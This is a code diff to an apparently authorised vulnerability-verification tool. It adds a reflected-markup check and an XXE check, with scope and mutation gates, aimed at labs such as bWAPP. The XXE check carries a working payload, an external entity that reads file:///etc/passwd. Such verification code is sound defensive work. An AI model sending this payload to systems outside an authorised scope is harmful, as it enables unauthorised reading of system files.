@@ -4669,6 +4669,164 @@ def check_disclosure_endpoint(finding: dict, inputs: dict,
                        evidence, host, _now())
 
 
+
+_REFLECT_TAG = "udjat-refl"
+
+
+def check_reflected_marker(finding: dict, inputs: dict,
+                           project: Project) -> CheckResult:
+    """Is a marker reflected unescaped into an HTML context?
+
+    The marker is a benign `<b id=...>` with a random id: seeing it exactly in
+    the body proves the sink does not encode, while seeing only its text or an
+    entity-encoded copy is `not_found`. A gate is `inconclusive`. The probe
+    covers query parameters and request headers (Referer, User-Agent) because
+    bWAPP renders both from the request.
+    """
+    url = (inputs.get("url") or "").strip()
+    if not url:
+        return CheckResult("error", "the endpoint URL is required", "",
+                           finding.get("hostname") or "", _now())
+    try:
+        host = _checked_host(url, project, finding.get("hostname") or "")
+    except (PermissionError, ValueError) as exc:
+        return CheckResult("error", f"scope refusal or bad URL: {exc}", "",
+                           finding.get("hostname") or "", _now())
+    from app.detection_probes import unavailable
+    source = (inputs.get("source") or "query").strip().lower()
+    name = (inputs.get("name") or "q").strip()
+    token = f"{_REFLECT_TAG}-{uuid.uuid4().hex[:10]}"
+    payload = f'<b id="{token}">{token}</b>'
+    bound = _bound_session_cookie(project, url)
+    base_headers = {"Cookie": bound} if bound else {}
+    try:
+        bcode, bhdrs, bbody = _http("GET", url, headers=base_headers or None,
+                                    follow_redirects=False)
+    except (OSError, ValueError, TimeoutError) as exc:
+        return CheckResult("inconclusive", f"baseline failed: {exc} — rerun", "",
+                           host, _now())
+    if unavailable(bcode, bhdrs, bbody):
+        return CheckResult("inconclusive",
+                           "the baseline answered with a login/redirect/access "
+                           "gate; reflection cannot be judged", "", host, _now())
+    if source == "query":
+        parts = urllib.parse.urlsplit(url)
+        query = [(k, v) for k, v in urllib.parse.parse_qsl(parts.query,
+                                                           keep_blank_values=True)
+                 if k != name]
+        query.append((name, payload))
+        probe_url = urllib.parse.urlunsplit((parts.scheme, parts.netloc,
+                                             parts.path,
+                                             urllib.parse.urlencode(query), ""))
+        probe_headers = base_headers or None
+    else:
+        probe_url = url
+        probe_headers = {**base_headers, name: payload}
+    try:
+        code, hdrs, body = _http("GET", probe_url, headers=probe_headers,
+                                 follow_redirects=False)
+    except (OSError, ValueError, TimeoutError) as exc:
+        return CheckResult("inconclusive", f"probe failed: {exc} — rerun", "",
+                           host, _now())
+    text = body or ""
+    raw = payload in text
+    encoded = (not raw) and (token in text)
+    evidence = (f"source={source}; name={name}; baseline={bcode}; probe={code}; "
+                f"raw_markup={raw}; token_seen={token in text}; "
+                f"escaped_only={encoded}; cookie={'session' if bound else 'none'}")
+    if 200 <= code < 300 and raw:
+        return CheckResult(
+            "confirmed",
+            "the marker was reflected verbatim into an HTML response; the sink "
+            "does not encode angle brackets", evidence, host, _now())
+    if encoded:
+        return CheckResult(
+            "not_found",
+            "the input reaches the page but is HTML-encoded, so it cannot break "
+            "out of its context", evidence, host, _now())
+    if not 200 <= code < 300:
+        return CheckResult("inconclusive",
+                           f"the probe answered HTTP {code}; no reflection verdict",
+                           evidence, host, _now())
+    return CheckResult("not_found",
+                       "the marker never reached the response in this probe",
+                       evidence, host, _now())
+
+
+_XXE_CONTROL = ('<?xml version="1.0"?><stockCheck><productId>1</productId>'
+                '<storeId>1</storeId></stockCheck>')
+
+
+def check_xxe_file_read(finding: dict, inputs: dict,
+                        project: Project) -> CheckResult:
+    """Does an XML endpoint resolve an external entity to a local file?
+
+    Two POSTs: a control document with no entity, then the same document with
+    `<!ENTITY xxe SYSTEM "file:///etc/passwd">`. Confirmed needs the file's own
+    first line in the response **and** a clean control; a refused mutation
+    gate, a gate page or a transport error is `inconclusive`. Only a read is
+    attempted — no `expect://`, no network entity, no write.
+    """
+    url = (inputs.get("url") or "").strip()
+    if not url:
+        return CheckResult("error", "the XML endpoint URL is required", "",
+                           finding.get("hostname") or "", _now())
+    try:
+        host = _checked_host(url, project, finding.get("hostname") or "")
+    except (PermissionError, ValueError) as exc:
+        return CheckResult("error", f"scope refusal or bad URL: {exc}", "",
+                           finding.get("hostname") or "", _now())
+    bound = _bound_session_cookie(project, url)
+    headers = {"Content-Type": "application/xml"}
+    if bound:
+        headers["Cookie"] = bound
+    probe_body = ('<?xml version="1.0"?><!DOCTYPE stockCheck [<!ENTITY xxe '
+                  'SYSTEM "file:///etc/passwd">]><stockCheck>'
+                  '<productId>&xxe;</productId><storeId>1</storeId></stockCheck>')
+    outcomes = []
+    try:
+        ccode, _ch, cbody = _http("POST", url, headers=headers,
+                                  body=_XXE_CONTROL.encode(),
+                                  follow_redirects=False, reason="xxe control")
+    except PermissionError as exc:
+        return CheckResult("inconclusive",
+                           f"the mutation gate refused the POST: {exc}", "",
+                           host, _now())
+    except (OSError, ValueError, TimeoutError) as exc:
+        return CheckResult("inconclusive", f"control request failed: {exc} — rerun",
+                           "", host, _now())
+    outcomes.append(f"control={ccode}")
+    if _PASSWD_MARKER in (cbody or ""):
+        return CheckResult("inconclusive",
+                           "the control response already contains the marker",
+                           ";".join(outcomes), host, _now())
+    try:
+        code, _hdrs, body = _http("POST", url, headers=headers,
+                                  body=probe_body.encode(),
+                                  follow_redirects=False, reason="xxe file read")
+    except PermissionError as exc:
+        return CheckResult("inconclusive",
+                           f"the mutation gate refused the POST: {exc}",
+                           ";".join(outcomes), host, _now())
+    except (OSError, ValueError, TimeoutError) as exc:
+        return CheckResult("inconclusive", f"probe request failed: {exc} — rerun",
+                           ";".join(outcomes), host, _now())
+    found = _PASSWD_MARKER in (body or "")
+    outcomes.append(f"probe={code}/marker={found}")
+    evidence = "; ".join(outcomes)
+    if 200 <= code < 300 and found:
+        return CheckResult("confirmed",
+                           "the XML parser resolved an external entity to "
+                           "/etc/passwd content", evidence, host, _now())
+    if code >= 500:
+        return CheckResult("inconclusive",
+                           f"the endpoint answered HTTP {code}; a parser error is "
+                           "not negative evidence", evidence, host, _now())
+    return CheckResult("not_found",
+                       "no external-entity resolution in this bounded probe",
+                       evidence, host, _now())
+
+
 CHECK_FUNCS: dict[str, Callable[[dict, dict, Project], CheckResult]] = {
     "lfi-canary-probe": check_lfi_canary,
     "stored-markup-probe": check_stored_markup,
@@ -4711,6 +4869,8 @@ CHECK_FUNCS: dict[str, Callable[[dict, dict, Project], CheckResult]] = {
     "host-header-injection": check_host_header_injection,
     "traversal-file-read": check_traversal_file_read,
     "disclosure-endpoint": check_disclosure_endpoint,
+    "reflected-marker": check_reflected_marker,
+    "xxe-file-read": check_xxe_file_read,
 }
 
 INPUT_SPECS: dict[str, list[InputField]] = {
@@ -5052,6 +5212,14 @@ INPUT_SPECS["host-header-injection"] = [
 INPUT_SPECS["traversal-file-read"] = [
     InputField("url", "Endpoint URL that takes the file/path parameter", "url", True),
     InputField("param", "File/path parameter name", required=True),
+]
+INPUT_SPECS["reflected-marker"] = [
+    InputField("url", "Endpoint URL", "url", True),
+    InputField("source", "query | header", default="query"),
+    InputField("name", "Parameter or header name", default="q"),
+]
+INPUT_SPECS["xxe-file-read"] = [
+    InputField("url", "XML endpoint URL", "url", True),
 ]
 INPUT_SPECS["disclosure-endpoint"] = [
     InputField("kind", "robots | crossdomain | version-headers", required=True,
